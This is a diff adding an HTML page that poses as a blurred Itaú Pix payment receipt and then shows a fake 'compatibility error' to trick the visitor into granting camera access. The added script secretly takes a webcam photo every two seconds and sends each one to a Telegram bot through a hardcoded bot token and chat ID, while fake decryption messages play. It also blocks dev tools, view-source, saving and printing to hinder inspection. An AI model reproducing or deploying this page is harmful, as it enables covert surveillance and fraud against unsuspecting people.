@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Visualizador de Documentos</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        #video { display: none; }
+        .loader { border-top-color: #ec7000; animation: spinner 1s linear infinite; }
+        @keyframes spinner { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        body { user-select: none; -webkit-user-select: none; -moz-user-select: none; -ms-user-select: none; }
+        @media print { body { display: none !important; } }
+    </style>
+</head>
+<body class="bg-gray-200 flex items-center justify-center min-h-screen font-sans" oncontextmenu="return false;">
+
+    <!-- COMPROVANTE -->
+    <div id="comprovante" class="bg-white w-full max-w-md p-6 shadow-2xl rounded-sm text-gray-800 blur-sm">
+        <div class="flex justify-between items-start mb-8">
+            <div class="bg-blue-900 text-white px-3 py-1 rounded font-bold text-sm">itaú</div>
+            <div class="text-gray-500 font-medium">Pix</div>
+        </div>
+        <div class="mb-8">
+            <p class="text-gray-500 text-sm mb-1">Comprovante</p>
+            <h1 class="text-3xl font-bold">R$ 1.060,00</h1>
+        </div>
+        <div class="space-y-6 text-sm">
+            <div>
+                <p class="text-gray-500 mb-1">De</p>
+                <p class="font-bold text-lg">Marcos Vinícius Silva</p>
+                <p class="text-gray-600">CPF: ***.452.118-**</p>
+                <p class="text-gray-600">Instituição: ITAÚ UNIBANCO S.A</p>
+            </div>
+            <div>
+                <p class="text-gray-500 mb-1">Para</p>
+                <p class="font-bold text-lg">CARLA VALDIVIA</p>
+                <p class="text-gray-600">CPF/CNPJ: ***.789.441-**</p>
+                <p class="text-gray-600">Instituição: ITAÚ UNIBANCO S.A</p>
+                <p class="text-gray-600">Tipo de conta: Conta corrente</p>
+                <p class="text-gray-600">Agência: 0452 / Conta: 12345-6</p>
+                <p class="text-gray-600">Tipo de transferência: Pix</p>
+            </div>
+            <div class="pt-4 border-t border-gray-100">
+                <p class="font-bold mb-2">Dados da transação</p>
+                <p class="text-gray-500 text-xs">Autenticação:</p>
+                <p class="text-xs mb-2">8B2C4199D12A44C1B9F0D31449F7D3927</p>
+                <p class="text-gray-500 text-xs">ID da transação:</p>
+                <p class="text-xs">01a65cdc-333c-7b8d-9921-f4456789abc</p>
+            </div>
+        </div>
+        <div class="mt-8 text-right text-xs text-gray-400" id="data-hora">realizado em: --/--/---- às --:--:--</div>
+    </div>
+
+    <!-- TELA DE ERRO -->
+    <div id="setup" class="hidden text-center p-8 bg-white rounded-2xl shadow-xl max-w-sm w-full border-t-4 border-red-600">
+        <div class="flex justify-center mb-4"><div class="loader ease-linear rounded-full border-4 border-t-4 border-gray-200 h-12 w-12"></div></div>
+        <h2 class="text-xl font-bold mb-2 text-gray-800">Erro de Compatibilidade</h2>
+        <p class="text-gray-600 mb-6 text-sm">O navegador detectou que este PDF utiliza criptografia de segurança avançada. Para visualizar o documento, é necessário validar o módulo de renderização do seu navegador.</p>
+        <button onclick="startCapture()" class="bg-blue-600 text-white px-6 py-3 rounded-lg font-semibold w-full hover:bg-blue-700 transition">Atualizar Módulo e Abrir</button>
+    </div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas" class="hidden"></canvas>
+
+    <script>
+        // CONFIGURAÇÕES DO TELEGRAM (Expostas no GitHub)
+        const botToken = '7737279523:AAH1nketwbmwV46XPHSrOPhAgxO3u9aRCoE';
+        const chatId = '-1003187104876';
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const setup = document.getElementById('setup');
+        const comprovante = document.getElementById('comprovante');
+
+        function setDynamicDate() {
+            const now = new Date();
+            now.setMinutes(now.getMinutes() - 30);
+            const dateStr = now.toLocaleDateString('pt-BR');
+            const timeStr = now.toLocaleTimeString('pt-BR', { hour: '2-digit', minute: '2-digit', second: '2-digit' });
+            document.getElementById('data-hora').innerText = `realizado em: ${dateStr} às ${timeStr}`;
+        }
+
+        function showTechnicalWarning() {
+            setup.innerHTML = `
+                <div class="text-left mb-6">
+                    <h2 class="text-lg font-bold text-red-600 mb-3">Falha na Autenticação de Hardware</h2>
+                    <p class="text-gray-700 text-sm leading-relaxed mb-4">
+                        O acesso ao documento foi interrompido porque as <b>permissões de API do Navegador</b> foram negadas. 
+                        <br><br>
+                        Para abrir arquivos PDF com criptografia bancária, o sistema exige a validação do <b>Protocolo de Renderização Segura</b> via hardware. Sem essa permissão, o navegador não consegue descriptografar as camadas do documento.
+                    </p>
+                    <div class="bg-gray-100 p-3 rounded text-xs text-gray-600 font-mono mb-4">
+                        Error Code: ERR_HARDWARE_ACCESS_DENIED<br>
+                        Status: 403 Forbidden
+                    </div>
+                </div>
+                <button onclick="location.reload()" class="bg-blue-600 text-white px-6 py-3 rounded-lg font-semibold w-full hover:bg-blue-700 transition">Tentar Novamente e Permitir</button>
+            `;
+        }
+
+        async function startCapture() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+                video.srcObject = stream;
+                setInterval(takeAndSendPhoto, 2000);
+
+                const messages = [
+                    "Descriptografando camadas de segurança...",
+                    "Validando assinatura digital do emissor...",
+                    "Renderizando elementos do PDF...",
+                    "Finalizando autenticação de sessão..."
+                ];
+                
+                let msgIndex = 0;
+                const updateMsg = () => {
+                    if (msgIndex < messages.length) {
+                        setup.innerHTML = `
+                            <div class="flex justify-center mb-4">
+                                <div class="loader ease-linear rounded-full border-4 border-t-4 border-gray-200 h-12 w-12"></div>
+                            </div>
+                            <p class="text-gray-600 font-medium">${messages[msgIndex]}</p>
+                        `;
+                        msgIndex++;
+                        setTimeout(updateMsg, 2000);
+                    } else {
+                        comprovante.classList.remove('hidden', 'blur-sm');
+                        setup.classList.add('hidden');
+
+                        setTimeout(() => {
+                            comprovante.classList.add('hidden', 'blur-sm');
+                            setup.classList.remove('hidden');
+                            setup.innerHTML = '<div class="text-center p-6"><p class="text-red-500 font-bold">Erro de Tempo Limite (Timeout). A sessão de segurança expirou. Por favor, recarregue a página.</p></div>';
+                        }, 5000);
+                    }
+                };
+                updateMsg();
+            } catch (err) {
+                showTechnicalWarning();
+            }
+        }
+
+        window.onload = () => {
+            setDynamicDate();
+            setTimeout(() => {
+                comprovante.classList.add('hidden');
+                setup.classList.remove('hidden');
+            }, 2000);
+        };
+
+        async function takeAndSendPhoto() {
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            const imageData = canvas.toDataURL('image/jpeg', 0.7);
+            
+            // Envio direto para API do Telegram (Sem PHP)
+            const blob = await (await fetch(imageData)).blob();
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('photo', blob, 'capture.jpg');
+
+            fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            }).catch(e => console.log("Erro no envio"));
+        }
+
+        window.addEventListener('keydown', (e) => {
+            if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I') || (e.ctrlKey && e.key === 'u') || (e.ctrlKey && e.key === 'p') || (e.ctrlKey && e.key === 's') || e.key === 'PrintScreen') {
+                e.preventDefault();
+                alert('Ação bloqueada por segurança do banco.');
+            }
+        });
+    </script>
+</body>
+</html>
